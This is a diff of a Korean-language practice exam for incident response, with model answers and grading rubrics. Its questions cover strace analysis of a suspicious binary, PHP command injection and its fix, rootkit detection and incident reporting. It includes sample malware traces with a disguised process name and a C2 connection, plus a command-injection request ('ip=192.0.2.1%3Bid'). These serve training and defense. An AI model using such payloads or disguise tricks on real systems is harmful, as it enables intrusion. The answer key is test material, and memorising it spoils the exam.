@@ -232,8 +293,8 @@ Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r 
 </details>
 </section>
 
-<section class="q" id="q16">
-<div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">비콘 분석</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q19">
+<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">비콘 분석</span><span class="tag">난이도 중</span></div>
 <p class="q-body">한 PC가 같은 외부 주소로 보낸 요청의 시각이 그림 K18-P1과 같다. 요청 간격의 평균(초)을 소수 첫째 자리까지 쓰시오.</p>
 <figure class="fig">
 <svg viewBox="0 0 720 120" role="img" xmlns="http://www.w3.org/2000/svg"><title>한 PC의 외부 요청 시각</title><defs></defs>
@@ -253,8 +314,26 @@ Wed Dec  9 02:41:18 2026 1 203.0.113.212 21904 /var/www/html/js/menu.js b _ i r 
 </details>
 </section>
 
-<section class="q" id="q17">
-<div class="q-head"><span class="q-no">17</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">원인 코드 수정</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q20">
+<div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">시스템 호출 추적</span><span class="tag">난이도 중</span></div>
+<p class="q-body">격리된 리눅스 분석 VM에서 의심 표본 upd를 strace로 추적한 결과의 일부다. ㉠ 자식 프로세스까지 따라가 줄 앞에 PID가 붙게 하는 strace 옵션을 쓰고, ㉡ 마지막 줄 connect의 반환값 <code>-1 EINPROGRESS</code>가 뜻하는 것을 쓰시오.</p>
+<div class="q-box"><pre><code>$ sudo strace ( ㉠ ) -e trace=%process,%file,%network -o t.txt ./upd
+$ grep -E 'execve|openat|connect' t.txt
+4410  execve("./upd", ["./upd"], 0x7ffd… /* 20 vars */) = 0
+4410  openat(AT_FDCWD, "/var/lib/.dbus/sysmond", O_WRONLY|O_CREAT|O_TRUNC, 0755) = 3
+4411  execve("/var/lib/.dbus/sysmond", ["[kswapd1]"], 0x7ffd… /* 20 vars */) = 0
+4411  connect(3, {sa_family=AF_INET, sin_port=htons(8443), sin_addr=inet_addr("203.0.113.77")}, 16) = -1 EINPROGRESS (Operation now in progress)</code></pre></div>
+<div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span> ㉠ -f ㉡ 비차단 소켓의 연결이 시작되어 아직 진행 중이라는 정상 반환이다(연결 실패가 아니다). 표본이 203.0.113.77의 8443번으로 연결을 시도했다.</p>
+<p>인정 답안: ㉠ "--follow-forks". ㉡ "연결 진행 중", "non-blocking connect의 정상 반환".</p>
+<p>채점 기준(3점): ㉠ 1점, ㉡ 2점. ㉡을 "연결 실패", "C&amp;C 서버가 응답하지 않음"으로 쓰면 ㉡ 0점.</p>
+<p>해설: <code>-f</code>는 fork·clone으로 생긴 자식 프로세스까지 추적하며, 여러 프로세스가 섞이므로 줄 앞에 PID를 붙인다. 그래서 4410(표본)과 4411(자식)의 행동을 나누어 읽을 수 있다. <code>-e trace=</code> 뒤의 <code>%process</code>·<code>%file</code>·<code>%network</code>는 시스템 호출 묶음(class) 이름이다. connect는 차단 소켓이면 연결이 끝날 때까지 기다리지만, 비차단 소켓이면 바로 돌아오면서 -1과 오류 코드 EINPROGRESS(진행 중)를 준다. 결과는 나중에 확인하는 방식이라 이 줄만으로 성공·실패를 판단하지 않는다. 이 결과에서 뽑을 침해 지표(IoC, Indicator of Compromise)는 숨김 경로 /var/lib/.dbus/sysmond, 커널 스레드처럼 보이게 준 프로세스 이름(argv[0]) [kswapd1], 목적지 203.0.113.77:8443이다. 대괄호 이름의 프로세스는 <code>/proc/PID/exe</code>가 실제 파일을 가리키는지로 진짜 커널 스레드와 구분한다.</p>
+</details>
+</section>
+
+<section class="q" id="q21">
+<div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">원인 코드 수정</span><span class="tag">난이도 중</span></div>
 <p class="q-body">다음 PHP 페이지는 <code>trace.php?ip=192.0.2.1%3Bid</code> 같은 요청을 받으면 id 명령까지 실행한다. 고친 코드에서 ㉠ 입력이 IP 주소 형식이 아니면 처리를 멈추는 조건문과 ㉡ <code>shell_exec</code>에 넘기는 문자열 부분을 각각 쓰시오.</p>
 <div class="q-box"><pre><code>&lt;?php
 $ip = $_GET['ip'] ?? '';
@@ -268,8 +347,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q18">
-<div class="q-head"><span class="q-no">18</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">범위 확인</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q22">
+<div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">(3점)</span><span class="tag">범위 확인</span><span class="tag">난이도 중</span></div>
 <p class="q-body">IP 주소와 도메인 수십 개가 한 줄에 하나씩 들어 있는 ioc.txt로 프록시 로그를 검색하려 한다. 각 줄을 정규식이 아닌 고정 문자열로 취급하고, 패턴을 파일에서 읽게 하는 grep 옵션 두 개를 쓰시오.</p>
 <div class="q-box"><pre><code>zcat -f /var/log/squid/access.log* | grep ( ㉠ ) ( ㉡ ) ioc.txt</code></pre></div>
 <div class="write-lines"></div>
@@ -284,8 +363,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 <!-- ====================================================== 서술형 -->
 <h2 id="p2">서술형</h2>
 
-<section class="q" id="q19">
-<div class="q-head"><span class="q-no">19</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">원격 셸과 방화벽</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q23">
+<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">원격 셸과 방화벽</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">인바운드 연결을 22·80·443번만 허용하는 방화벽 뒤의 웹 서버에서 공격자가 원격 셸을 얻었다. ① 이 원격 셸이 방화벽을 통과할 수 있었던 원리를 연결 방향 중심으로 설명하고, ② 서버에서 이 셸을 찾아낼 수 있는 근거 두 가지와 ③ 재발 방지 대책 세 가지를 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -300,8 +379,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q20">
-<div class="q-head"><span class="q-no">20</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">루트킷 탐지</span><span class="tag">난이도 상</span></div>
+<section class="q" id="q24">
+<div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">루트킷 탐지</span><span class="tag">난이도 상</span></div>
 <p class="q-body">루트킷 탐지에 쓰는 교차 관점 비교 기법을 ① 원리, ② 정적으로 링크된 도구를 외부 매체에서 실행하는 이유, ③ 이 방법으로도 찾기 어려운 경우와 그때의 대안으로 나누어 서술하시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -312,12 +391,12 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 <li>③ 적재형 커널 모듈, 곧 LKM(Loadable Kernel Module) 루트킷이 시스템 호출이나 /proc의 내용 자체를 바꾸면 정적 도구도 같은 거짓 결과를 받는다. 이때는 시스템 밖의 관점을 쓴다: 경계 방화벽·네트워크 탭으로 본 연결, 다른 매체로 부팅한 뒤의 디스크 검사(패키지 해시 비교), 메모리 덤프 분석, 커널 오염(Kernel Taint) 값과 커널 메시지 확인.</li>
 </ul>
 <p>채점 기준(12점): ① 3.6점(다른 경로 비교 2.4 + 어긋남 = 은닉 1.2), ② 3.6점(교체·선적재 회피 2.4 + 외부 매체 1.2), ③ 4.8점(커널 층 한계 2.4 + 대안 2개 각 1.2).</p>
-<p>해설: 교차 관점 비교(Cross-View Comparison)의 강점은 시그니처를 몰라도 은닉 자체를 드러낸다는 것이다. 다만 "정적 도구에 보이면 사용자 모드, 정적 도구에도 안 보이고 외부에서만 보이면 커널 모드(Kernel Mode)"라는 판단은 근거의 강도를 말할 뿐 커널 층이 깨끗하다는 증명은 아니다. 관리자 권한이 탈취된 시스템은 결국 재설치한다(21번).</p>
+<p>해설: 교차 관점 비교(Cross-View Comparison)의 강점은 시그니처를 몰라도 은닉 자체를 드러낸다는 것이다. 다만 "정적 도구에 보이면 사용자 모드, 정적 도구에도 안 보이고 외부에서만 보이면 커널 모드(Kernel Mode)"라는 판단은 근거의 강도를 말할 뿐 커널 층이 깨끗하다는 증명은 아니다. 관리자 권한이 탈취된 시스템은 결국 재설치한다(25번).</p>
 </details>
 </section>
 
-<section class="q" id="q21">
-<div class="q-head"><span class="q-no">21</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">근절·복구</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q25">
+<div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">근절·복구</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">루트킷이 확인된 리눅스 서버를 "의심 파일만 지우고 재부팅"하지 않고 재설치해야 하는 이유를 쓰고, 재설치·복구할 때 지켜야 할 사항을 세 가지 이상 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -331,8 +410,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q22">
-<div class="q-head"><span class="q-no">22</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">공격 기법 구분</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q26">
+<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">공격 기법 구분</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
 <p class="q-body">드라이브 바이 다운로드, 워터링 홀, 스피어 피싱을 ① 각 용어가 가리키는 것(감염 방식, 표적 선택 방식, 전달 방식 중 무엇인지), ② 공격자의 움직임, ③ 로그에서 보이는 특징으로 구분해 서술하시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -347,8 +426,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q23">
-<div class="q-head"><span class="q-no">23</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">외부 재현 실패</span><span class="tag">난이도 상</span></div>
+<section class="q" id="q27">
+<div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">외부 재현 실패</span><span class="tag">난이도 상</span></div>
 <p class="q-body">회사 직원 여러 명이 같은 협회 사이트를 방문한 뒤 감염되었으나, 외부 점검 업체는 그 사이트에서 악성코드를 찾지 못했다. ① 점검 업체가 찾지 못한 가능한 이유를 쓰고, ② 회사가 이를 확인할 수 있는 방법 두 가지를 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -362,8 +441,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q24">
-<div class="q-head"><span class="q-no">24</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">악성코드 분석</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q28">
+<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">악성코드 분석</span><span class="tag">난이도 중</span></div>
 <p class="q-body">① 정적 분석과 동적 분석의 차이를 방법·장점·한계로 비교하고, ② 샌드박스에서 실행했는데 아무 행위도 관찰되지 않은 경우의 가능한 원인 두 가지와 대응을 쓰시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -377,8 +456,8 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
-<section class="q" id="q25">
-<div class="q-head"><span class="q-no">25</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">침해 지표</span><span class="tag">난이도 상</span></div>
+<section class="q" id="q29">
+<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">침해 지표</span><span class="tag">난이도 상</span></div>
 <p class="q-body">사고 PC 한 대를 분석해 악성 파일의 해시값을 얻었다. ① 해시값만으로 차단·탐지할 때의 한계를 쓰고, ② 함께 추출해야 할 지표의 종류를 세 가지 이상 예와 함께 쓰고, ③ 이 지표로 사고 범위를 확정하는 절차를 서술하시오.</p>
 <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
 <details class="ans"><summary>모범답안과 해설</summary>
@@ -393,11 +472,32 @@ echo '&lt;pre&gt;' . htmlspecialchars(shell_exec('traceroute -n ' . $ip)) . '&lt
 </details>
 </section>
 
+<section class="q" id="q30">
+<div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">서술형</span><span class="tag">(12점)</span><span class="tag">사고 보고서</span><span class="tag">난이도 중</span></div>
+<p class="q-body">다음 사고의 침해사고 보고서를 쓰려고 한다. ① 개요·원인·영향 항목에 들어갈 내용을 이 사고에 맞추어 쓰고, ② 보고서의 나머지 항목 네 가지를 이름과 담을 내용으로 쓰고, ③ 보고서를 쓸 때 지켜야 할 원칙 두 가지를 쓰시오.</p>
+<div class="q-box"><pre><code>- 12-16 14:05 KST  web08(10.0.0.28, Apache, 실행 계정 www-data)의 게시판 첨부 기능으로 웹셸 note.php 업로드
+                   (첨부 파일을 확장자 검사 없이 PHP가 실행되는 디렉터리에 저장)
+- 12-16 14:07       웹셸로 www-data 권한 명령 실행, DB 접속 정보가 든 config.php를 읽음(감사 로그로 확인)
+- 12-16 16:22       웹 방화벽 경보로 탐지, 16:40 web08 격리
+- root 권한 획득 흔적은 없음. DB 서버의 같은 시간대 접속 기록은 아직 분석 중</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ul>
+<li>① 개요: 12-16 14:05(KST) web08에 게시판 첨부 기능을 통해 웹셸이 올라가 www-data 권한으로 명령이 실행되었고, 16:22 웹 방화벽(WAF, Web Application Firewall) 경보로 탐지해 16:40 격리했다. 원인: 첨부 기능이 파일 형식·확장자를 검증하지 않고 PHP가 실행되는 디렉터리에 저장한 것(파일 업로드 취약점[File Upload Vulnerability]). 영향: www-data 권한의 명령 실행과 config.php의 DB 접속 정보 열람은 확인된 사실이고, 그 정보로 DB에 접근했는지·자료가 유출됐는지는 미확인(분석 중)이며, root 획득 흔적은 없다.</li>
+<li>② 타임라인: 시간대를 밝히고 사건마다 근거 로그를 표시한 시간순 기록. 조치: 격리·근절·복구 내역과 각 시각(예: 16:40 격리, 웹셸 삭제, 첨부 기능 수정, DB 계정 암호 교체). 권고: 재발 방지(업로드 확장자 허용 목록, 업로드 디렉터리의 실행 금지), 탐지 보강, 절차 개선. 부록: 침해 지표 목록(note.php 해시, 접속 IP), 증거 해시, 연계 보관 기록.</li>
+<li>③ 원칙: (가) 확인된 사실과 추정을 구분해 쓴다. (나) 시각에는 시간대를 밝히고, 주장마다 근거가 된 로그·값을 함께 적는다. "악성 IP 차단"처럼 일반론이 아니라 이 사고의 고유명사·값으로 쓴다는 것도 인정.</li>
+</ul>
+<p>채점 기준(12점): ① 개요·원인·영향 각 1.6점 = 4.8점(영향에서 확인과 미확인을 구분하지 않으면 영향 0.8점). ② 항목 네 개 각 1.2점 = 4.8점(이름만 쓰고 내용이 없으면 각 0.6점). ③ 원칙 두 개 각 1.2점 = 2.4점.</p>
+<p>해설: 보고서의 영향 항목은 가장 다투기 쉬운 곳이다. "DB 정보가 유출되었다"고 단정하면 근거 없는 주장이 되고, "피해 없음"이라고 쓰면 분석이 끝나지 않은 위험을 덮는다. 그래서 확인된 것(명령 실행, 설정 파일 열람)과 미확인인 것(DB 접근·유출)을 나눠 쓰고, 미확인 항목은 추가 분석 계획을 붙인다. 웹셸(Web Shell)로 설정 파일을 읽었으므로 근절·복구에는 DB 접속 계정의 암호 교체가 반드시 들어가야 한다. 연계 보관성(Chain of Custody)은 증거를 누가, 언제, 어떻게 다뤘는지를 끊김 없이 기록해 증거가 바뀌지 않았음을 보이는 것이다. 개인정보 유출이 확인되면 법령이 정한 기한 안에 신고·통지해야 하며 그 대상과 기한은 K21에서 다룬다.</p>
+</details>
+</section>
+
 <!-- ====================================================== 실무형 -->
 <h2 id="p3">실무형</h2>
 
-<section class="q" id="q26">
-<div class="q-head"><span class="q-no">26</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">웹 서버 사고 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q31">
+<div class="q-head"><span class="q-no">31</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">웹 서버 사고 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
 <p class="q-body">웹 서버 web03(10.0.0.17, Apache, 서버 시간대 KST)에서 수집한 기록이다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] /var/log/apache2/access.log (셸 프로세스를 종료한 뒤 확보한 사본)
 198.51.100.140 - - [09/Dec/2026:01:15:20 +0900] "GET /cgi-bin/nslookup.cgi?domain=example.com HTTP/1.1" 200 731 "-" "python-requests/2.31.0"
@@ -428,8 +528,8 @@ Dec  9 01:22:05 web03 kernel: [40211.118342] WEB-OUT IN= OUT=eth0 SRC=10.0.0.17 
 </details>
 </section>
 
-<section class="q" id="q27">
-<div class="q-head"><span class="q-no">27</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">루트킷 판단</span><span class="tag">난이도 상</span></div>
+<section class="q" id="q32">
+<div class="q-head"><span class="q-no">32</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">루트킷 판단</span><span class="tag">난이도 상</span></div>
 <p class="q-body">경계 방화벽에서 db03(10.0.0.31)이 203.0.113.200의 8443번으로 10분마다 새 연결을 여는 것이 확인되었다. 각 연결은 다음 연결이 열릴 때까지 유지되며, 담당자가 아래 명령을 실행하는 동안에도 방화벽 세션 표에는 db03의 그 연결 하나가 ESTABLISHED 상태로 남아 있었다. 담당자는 db03에서 읽기 전용 매체의 정적 도구로 다음을 확인했다. 그림 K18-P2는 결과를 정리할 표다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code># ss -tanp | grep -c 203.0.113.200
 0
@@ -474,8 +574,8 @@ cat: can't open '/etc/ld.so.preload': No such file or directory
 </details>
 </section>
 
-<section class="q" id="q28">
-<div class="q-head"><span class="q-no">28</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">PC 감염 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
+<section class="q" id="q33">
+<div class="q-head"><span class="q-no">33</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">PC 감염 분석</span><span class="tag">난이도 상</span><span class="tag hot">빈출</span></div>
 <p class="q-body">사내 PC 10.30.1.50의 사용자는 "여행 사이트에서 일정만 봤다"고 한다. 프록시 로그(Squid 기본 형식)와 PC의 Sysmon 기록이다. 1796878991은 2026-12-10 14:03:11 KST다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] 프록시 로그
 ① 1796878991.020    210 10.30.1.50 TCP_MISS/200 35120 GET http://travel.example.com/ - HIER_DIRECT/203.0.113.61 text/html
@@ -505,8 +605,8 @@ cat: can't open '/etc/ld.so.preload': No such file or directory
 </details>
 </section>
 
-<section class="q" id="q29">
-<div class="q-head"><span class="q-no">29</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">표적 감염 분석</span><span class="tag">난이도 상</span></div>
+<section class="q" id="q34">
+<div class="q-head"><span class="q-no">34</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">표적 감염 분석</span><span class="tag">난이도 상</span></div>
 <p class="q-body">연구기관 A(출구 공인 IP 192.0.2.0/24)의 직원 세 명이 같은 날 감염되었다. 세 사람 모두 연구자 커뮤니티 포털(portal.example.org)을 방문했다. A 기관의 기록과 포털 운영자가 협조해 제공한 기록이다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] A 기관 프록시 로그(일부, 세 사람 모두 같은 형태)
 1796…    131 10.40.2.11 TCP_MISS/200 48547 GET http://portal.example.org/assets/main.js - HIER_DIRECT/203.0.113.90 application/javascript
@@ -540,8 +640,8 @@ Dec  9 23:48:10 portal sshd[4122]: Accepted password for deploy from 203.0.113.1
 </details>
 </section>
 
-<section class="q" id="q30">
-<div class="q-head"><span class="q-no">30</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">행위 분석</span><span class="tag">난이도 중</span></div>
+<section class="q" id="q35">
+<div class="q-head"><span class="q-no">35</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">행위 분석</span><span class="tag">난이도 중</span></div>
 <p class="q-body">메일로 들어온 invoice.exe를 격리된 윈도우 10 분석 VM(관리자 권한 계정)에서 실행하고 다음 결과를 얻었다. 물음에 답하시오.</p>
 <div class="q-box"><pre><code>[A] 전후 비교
 Files added: 2
@@ -571,7 +671,7 @@ User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:45.0) Gecko/20100101 Firefox/
 <li>(3) ① 정상 드라이버 구성 요소가 설치되는 위치가 아닌 ProgramData 아래에 있고, 메일 첨부 파일이 만들어 낸 파일이다([B]에서 부모 프로세스가 invoice.exe). ② 설치 직후 원본을 지우고 외부 도메인으로 주기적 요청을 보내며, 사용자 에이전트가 실제 OS(윈도우 10 분석 VM)와 맞지 않는 윈도우 7(Windows NT 6.1)의 고정 문자열이다. 그 밖에 코드 서명(Code Signing)이 없거나 서명자가 제조사와 다른 점도 인정.</li>
 </ul>
 <p>채점 기준(16점): (1) 네 항목 각 2.25점(9점). (2) 지문의 여섯 종류 중 서로 다른 종류의 지표 5개 각 1점(같은 종류 반복은 1개로 계산. 경로와 해시는 같은 "파일" 종류). (3) 근거 2개 각 1점.</p>
-<p>해설: 동적 분석(Dynamic Analysis)의 결과는 "설치 → 지속성 → 은폐 → 통신" 골격으로 정리하면 빠짐이 없다. 예약 작업은 C:\Windows\System32\Tasks 아래 같은 이름의 파일로도 남으므로 전후 비교에 보인다. <code>/tn</code>·<code>/tr</code>·<code>/sc</code>·<code>/rl</code>·<code>/f</code> 옵션의 뜻은 <a href="../concepts/k18-incident-scenarios.html#s7">개념편 7절</a>에 있다. 이름이 그럴듯해도 경로·부모 프로세스·서명으로 판단한다. 25번 해설처럼 고통의 피라미드로 묶으면 경로와 작업 이름은 둘 다 호스트 아티팩트 한 층이지만, 이 문제는 지문에서 "파일"과 "자동 실행 위치"를 다른 종류로 나눠 주었으므로 따로 센다. 지표는 해시만이 아니라 경로·작업 이름·도메인·IP·네트워크 아티팩트·행위를 섞어야 공격자가 파일을 다시 만들어도 탐지가 유지된다.</p>
+<p>해설: 동적 분석(Dynamic Analysis)의 결과는 "설치 → 지속성 → 은폐 → 통신" 골격으로 정리하면 빠짐이 없다. 예약 작업은 C:\Windows\System32\Tasks 아래 같은 이름의 파일로도 남으므로 전후 비교에 보인다. <code>/tn</code>·<code>/tr</code>·<code>/sc</code>·<code>/rl</code>·<code>/f</code> 옵션의 뜻은 <a href="../concepts/k18-incident-scenarios.html#s7">개념편 7절</a>에 있다. 이름이 그럴듯해도 경로·부모 프로세스·서명으로 판단한다. 29번 해설처럼 고통의 피라미드로 묶으면 경로와 작업 이름은 둘 다 호스트 아티팩트 한 층이지만, 이 문제는 지문에서 "파일"과 "자동 실행 위치"를 다른 종류로 나눠 주었으므로 따로 센다. 지표는 해시만이 아니라 경로·작업 이름·도메인·IP·네트워크 아티팩트·행위를 섞어야 공격자가 파일을 다시 만들어도 탐지가 유지된다.</p>
 </details>
 </section>
 
@@ -582,15 +682,17 @@ User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:45.0) Gecko/20100101 Firefox/
 <table>
 <thead><tr><th class="c">번호</th><th>모범답안</th><th class="c">번호</th><th>모범답안</th></tr></thead>
 <tbody>
-<tr><td class="c">01</td><td>2026-12-11 01:22:40</td><td class="c">10</td><td>㉠ 처리 시간(ms) ㉡ 1796905259.572</td></tr>
-<tr><td class="c">02</td><td>㉠ 로그인 UID 미설정(데몬이 띄움) ㉡ [나], auid=1001</td><td class="c">11</td><td>4D 5A ("MZ")</td></tr>
-<tr><td class="c">03</td><td>㉠ execve ㉡ -k ㉢ /etc/audit/rules.d/</td><td class="c">12</td><td>㉠ 크기 0 iframe으로 외부 주소 요청 ㉡ 업로드(i), siteop</td></tr>
-<tr><td class="c">04</td><td>㉠ | (파이프) ㉡ 명령 삽입</td><td class="c">13</td><td>워터링 홀</td></tr>
-<tr><td class="c">05</td><td>㉠ ESTABLISHED,RELATED 허용 줄 누락 ㉡ LOG가 REJECT 뒤</td><td class="c">14</td><td>11, 13, 22</td></tr>
-<tr><td class="c">06</td><td>Egress 필터링</td><td class="c">15</td><td>UTF-16LE + Base64</td></tr>
-<tr><td class="c">07</td><td>㉠ exe 링크가 /dev/shm/.k를 가리킴 ㉡ /etc/ld.so.preload</td><td class="c">16</td><td>120.5초</td></tr>
-<tr><td class="c">08</td><td>8192 + 4096 + 512 + 1</td><td class="c">17</td><td>㉠ filter_var(…, FILTER_VALIDATE_IP) 실패 시 중단 ㉡ escapeshellarg($ip)</td></tr>
-<tr><td class="c">09</td><td>12-07 01:13:30</td><td class="c">18</td><td>㉠ -F ㉡ -f</td></tr>
+<tr><td class="c">01</td><td>㉠ 지속성 ㉡ 권한 상승 ㉢ 초기 침투</td><td class="c">12</td><td>12-07 01:13:30</td></tr>
+<tr><td class="c">02</td><td>㉠ 리버스 셸 ㉡ 루트킷 ㉢ 드라이브 바이 다운로드</td><td class="c">13</td><td>㉠ 처리 시간(ms) ㉡ 1796905259.572</td></tr>
+<tr><td class="c">03</td><td>2026-12-11 01:22:40</td><td class="c">14</td><td>4D 5A ("MZ")</td></tr>
+<tr><td class="c">04</td><td>㉠ 체류 시간 ㉡ 42분 43초</td><td class="c">15</td><td>㉠ 크기 0 iframe으로 외부 주소 요청 ㉡ 업로드(i), siteop</td></tr>
+<tr><td class="c">05</td><td>㉠ 로그인 UID 미설정(데몬이 띄움) ㉡ [나], auid=1001</td><td class="c">16</td><td>워터링 홀</td></tr>
+<tr><td class="c">06</td><td>㉠ execve ㉡ -k ㉢ /etc/audit/rules.d/</td><td class="c">17</td><td>11, 13, 22</td></tr>
+<tr><td class="c">07</td><td>㉠ | (파이프) ㉡ 명령 삽입</td><td class="c">18</td><td>UTF-16LE + Base64</td></tr>
+<tr><td class="c">08</td><td>㉠ ESTABLISHED,RELATED 허용 줄 누락 ㉡ LOG가 REJECT 뒤</td><td class="c">19</td><td>120.5초</td></tr>
+<tr><td class="c">09</td><td>Egress 필터링</td><td class="c">20</td><td>㉠ -f ㉡ 비차단 연결 진행 중(실패 아님)</td></tr>
+<tr><td class="c">10</td><td>㉠ exe 링크가 /dev/shm/.k를 가리킴 ㉡ /etc/ld.so.preload</td><td class="c">21</td><td>㉠ filter_var(…, FILTER_VALIDATE_IP) 실패 시 중단 ㉡ escapeshellarg($ip)</td></tr>
+<tr><td class="c">11</td><td>8192 + 4096 + 512 + 1</td><td class="c">22</td><td>㉠ -F ㉡ -f</td></tr>
 </tbody>
 </table>
 </div>
